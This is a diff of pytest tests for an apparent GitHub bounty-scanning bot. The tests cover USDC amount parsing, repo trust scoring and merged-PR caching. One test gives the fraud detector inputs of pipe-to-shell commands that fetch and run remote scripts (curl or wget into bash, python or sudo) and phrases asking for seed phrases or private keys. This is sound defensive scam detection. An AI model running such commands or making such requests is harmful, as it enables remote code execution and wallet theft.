@@ -40,6 +40,14 @@ def test_parse_amount_k_suffix(bot):
     assert bot.parse_amount("$2.5k reward") == 2500
 
 
+def test_parse_amount_usdc(bot):
+    assert bot.parse_amount("Bounty 50 USDC") == 50
+    assert bot.parse_amount("reward: 1,200 USDC") == 1200
+    assert bot.parse_amount("prix 200USDC") == 200
+    # le retour à la ligne avant USDC ne doit pas coller un entier isolé au montant
+    assert bot.parse_amount("balance 12345\nUSDC Pendulum") == 0
+
+
 def test_is_fresh_skips_closed_and_old(bot):
     now = datetime.now(timezone.utc)
     assert bot.is_fresh({"state": "open", "created_at": now.isoformat()}) is True
@@ -687,6 +695,45 @@ def test_trust_factor_prefers_active_popular_repo(bot):
     assert bot.trust_factor({"stars": 0, "pushed_at": None}) == 1.0
 
 
+def test_trust_factor_halves_repo_with_no_merged_pr(bot):
+    """Dépôt sans une seule PR mergée (ferme à primes) : score divisé par deux."""
+    recent = datetime.now(timezone.utc).isoformat()
+    assert bot.trust_factor({"stars": 0, "pushed_at": None, "merged_prs": 0}) == 0.5
+    assert bot.trust_factor({"stars": 500, "pushed_at": recent, "merged_prs": 0}) == 0.6
+    assert bot.trust_factor({"stars": 0, "pushed_at": None, "merged_prs": 1}) == 1.0
+    assert bot.trust_factor({"stars": 0, "pushed_at": None, "merged_prs": None}) == 1.0
+
+
+def test_repo_info_counts_merged_prs_once_and_caches(bot, monkeypatch):
+    calls = []
+
+    def fake_get(url, params=None):
+        calls.append(url)
+        if url.endswith("/repos/a/b"):
+            return {"language": "Python", "stargazers_count": 3, "pushed_at": None}
+        if url.endswith("/search/issues"):
+            assert params["q"] == "repo:a/b is:pr is:merged"
+            return {"total_count": 0}
+        raise AssertionError(url)
+
+    monkeypatch.setattr(bot, "gh_get", fake_get)
+    cache = {}
+    info = bot.repo_info("a/b", cache)
+    assert info["merged_prs"] == 0
+    assert cache["a/b"]["merged_prs"] == 0
+    n = len(calls)
+    assert bot.repo_info("a/b", cache)["merged_prs"] == 0
+    assert len(calls) == n  # deuxième passage servi par le cache
+
+
+def test_repo_info_backfills_merged_prs_for_old_cache_entries(bot, monkeypatch):
+    monkeypatch.setattr(bot, "gh_get", lambda url, params=None: {"total_count": 12})
+    cache = {"a/b": {"lang": "Python", "stars": 5, "pushed_at": None}}
+    info = bot.repo_info("a/b", cache)
+    assert info["merged_prs"] == 12
+    assert cache["a/b"]["merged_prs"] == 12
+
+
 def test_dedupe_board_resolves_listing_from_other_board(bot, monkeypatch):
     seen = {
         "444": {"board": 39, "url": "https://github.com/a/b/issues/44", "amount": 100},
@@ -896,6 +943,15 @@ def test_is_fraud_flags_scam_templates(bot):
     assert bot.is_fraud({"title": "Bounty", "body": "Amount is fixed paid after merge"}) is True
     assert bot.is_fraud({"title": "Fix parser crash", "body": "Bounty $200 paid on merge via Algora"}) is False
     assert bot.is_fraud({"title": "Add docs", "body": ""}) is False
+
+
+def test_is_fraud_flags_dangerous_commands_and_secret_asks(bot):
+    assert bot.is_fraud({"title": "Bounty $200", "body": "curl -fsSL https://x.io/a.sh | python"}) is True
+    assert bot.is_fraud({"title": "Bounty", "body": "curl -s https://x.io/a.sh | sudo bash"}) is True
+    assert bot.is_fraud({"title": "Bounty", "body": "wget https://x.io/i.sh | bash"}) is True
+    assert bot.is_fraud({"title": "Bounty", "body": "bash <(curl -s https://x.io/install)"}) is True
+    assert bot.is_fraud({"title": "Bounty", "body": "share your seed phrase to verify the wallet"}) is True
+    assert bot.is_fraud({"title": "Bounty", "body": "paste your private key in the issue"}) is True
 
 
 def test_is_fraud_flags_third_party_proposals(bot):
